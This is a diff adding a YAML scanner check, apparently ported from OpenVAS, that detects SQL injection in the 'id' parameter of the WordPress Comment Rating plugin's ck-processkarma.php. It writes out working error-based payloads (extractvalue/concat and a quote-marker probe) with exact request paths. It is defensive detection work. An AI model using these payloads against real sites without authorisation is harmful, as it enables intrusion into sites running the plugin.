@@ -1,0 +1,178 @@
+# WordPress Comment Rating plugin 2.9.23 ck-processkarma.php 'id' SQL injection (no CVE)
+#
+# wp-content/plugins/comment-rating/ck-processkarma.php?path=1&action=1&id=<value> pastes id into a query
+# and prints the database error.
+#
+# Detection (benign, read-only), in the web root, /wordpress and /wp:
+#   1. id=1 AND extractvalue(1,concat(0x7e,<a>*<b>)) (and the single-quoted form): the database raises
+#      "XPATH syntax error: '~<a×b>'" carrying the product of two random 6-digit operands, QoD 97.
+#   2. fallback, QoD 75: id=1'<random tag> makes MySQL quote the tag in "You have an error in your SQL syntax",
+#      while id=1 raises no such error.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_wordpress_comment_rating_plugin_sql_vuln.nasl (GPL-2.0-only).
+# Improvement: computed-product proof and a plain-id control instead of a bare error string.
+uid: 10ddab04-8ffa-4666-8d05-841bd55ebd25
+name: "WordPress Comment Rating plugin id SQL injection"
+description: |
+  Tests the Comment Rating plugin for WordPress for SQL injection through the id parameter of
+  ck-processkarma.php. In the web root, /wordpress and /wp, the test sends id values that make the database raise
+  an XPath error carrying the product of two random numbers, and as a fallback a single quote followed by a
+  random tag that MySQL quotes in its syntax error, while a plain numeric id raises none. The correct product, or
+  the quoted tag only for the injected id, confirms that the parameter reaches the query. Nothing is read or
+  changed.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.25
+tags: [wordpress, comment-rating, wordpress-plugin, php, mysql, sqli, error-based, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ a: rand_int(100000, 999999), b: rand_int(100000, 999999), tag: "Noctis" + rand_str(10) }'
+    store_as: m
+
+  - id: mint-product
+    action: script
+    code: '"" + (m.a * m.b)'
+    store_as: prod
+
+  - id: init-proof
+    action: set_var
+    var_name: proof
+    var_value: ""
+
+  - id: init-qod
+    action: set_var
+    var_name: lvl
+    var_value: 0
+
+  - id: init-num-r
+    action: set_var
+    var_name: num_r
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/wordpress", "/wp"]
+      var: dir
+
+  - id: init-quo-r
+    action: set_var
+    var_name: quo_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-mark-r
+    action: set_var
+    var_name: mark_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl-r
+    action: set_var
+    var_name: ctl_r
+    var_value: {status: 0, body: ""}
+
+  - id: inject-numeric
+    action: http_request
+    method: GET
+    path: "{{dir}}/wp-content/plugins/comment-rating/ck-processkarma.php?path=1&action=1&id=1%20AND%20extractvalue(1,concat(0x7e,{{m.a}}*{{m.b}}))"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'proof == ""'
+    store_as: num_r
+
+  - id: verdict-numeric
+    action: script
+    code: |
+      if proof == "" && type_of(num_r.body) == "string" && egrep("XPATH syntax error: (?:'|&#0?39;|&#x27;|&apos;)?~" + prod + "(?:[^0-9]|$)", num_r.body) != "" { "XPATH syntax error: ~" + prod } else { proof }
+    store_as: proof
+
+  - id: inject-quoted
+    action: http_request
+    method: GET
+    path: "{{dir}}/wp-content/plugins/comment-rating/ck-processkarma.php?path=1&action=1&id=1%27%20AND%20extractvalue(1,concat(0x7e,{{m.a}}*{{m.b}}))%20AND%20%271%27=%271"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'proof == ""'
+    store_as: quo_r
+
+  - id: verdict-quoted
+    action: script
+    code: |
+      if proof == "" && type_of(quo_r.body) == "string" && egrep("XPATH syntax error: (?:'|&#0?39;|&#x27;|&apos;)?~" + prod + "(?:[^0-9]|$)", quo_r.body) != "" { "XPATH syntax error: ~" + prod } else { proof }
+    store_as: proof
+
+  - id: mark-qod
+    action: script
+    code: 'if proof != "" { 97 } else { 0 }'
+    store_as: lvl
+
+  - id: inject-marker
+    action: http_request
+    method: GET
+    path: "{{dir}}/wp-content/plugins/comment-rating/ck-processkarma.php?path=1&action=1&id=1%27{{m.tag}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'proof == ""'
+    store_as: mark_r
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{dir}}/wp-content/plugins/comment-rating/ck-processkarma.php?path=1&action=1&id=1"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'proof == "" && mark_r.status != 0'
+    store_as: ctl_r
+
+  - id: verdict-marker
+    action: script
+    code: |
+      let mb = if type_of(mark_r.body) == "string" { mark_r.body } else { "" };
+      let cb = if type_of(ctl_r.body) == "string" { ctl_r.body } else { "" };
+      if proof == "" && ctl_r.status != 0 && egrep("You have an error in your SQL syntax;[^\\n]*" + m.tag, mb) != "" && egrep("You have an error in your SQL syntax", cb) == "" { "SQL syntax error quoting " + m.tag } else { proof }
+    store_as: proof
+
+  - id: mark-qod2
+    action: script
+    code: 'if proof == "" { 0 } else if lvl == 97 { 97 } else { 75 }'
+    store_as: lvl
+
+  - id: report-strong
+    action: match
+    source: proof
+    pattern: 'XPATH syntax error'
+    condition: 'lvl == 97'
+    on_match:
+      finding:
+        title: "WordPress Comment Rating plugin id SQL injection"
+        description: "The id parameter of the Comment Rating plugin made the database evaluate an injected expression and print its computed result in an error message. The parameter is injectable."
+        remediation: "Remove or update the Comment Rating plugin (comment-rating) and turn off database error display."
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "{{proof}} ({{dir}}/wp-content/plugins/comment-rating/ck-processkarma.php, id parameter)"
+      stop: true
+
+  - id: report-weak
+    action: match
+    source: proof
+    pattern: 'SQL syntax error quoting'
+    condition: 'lvl == 75'
+    on_match:
+      finding:
+        title: "WordPress Comment Rating plugin id SQL injection"
+        description: "A single quote in the id parameter of the Comment Rating plugin produced a MySQL syntax error quoting a random marker, while a plain numeric id produced none. The parameter is injectable."
+        remediation: "Remove or update the Comment Rating plugin (comment-rating) and turn off database error display."
+        confidence_delta: 0.50
+        qod: 75
+        evidence: "{{proof}} ({{dir}}/wp-content/plugins/comment-rating/ck-processkarma.php, id parameter)"
+      stop: true
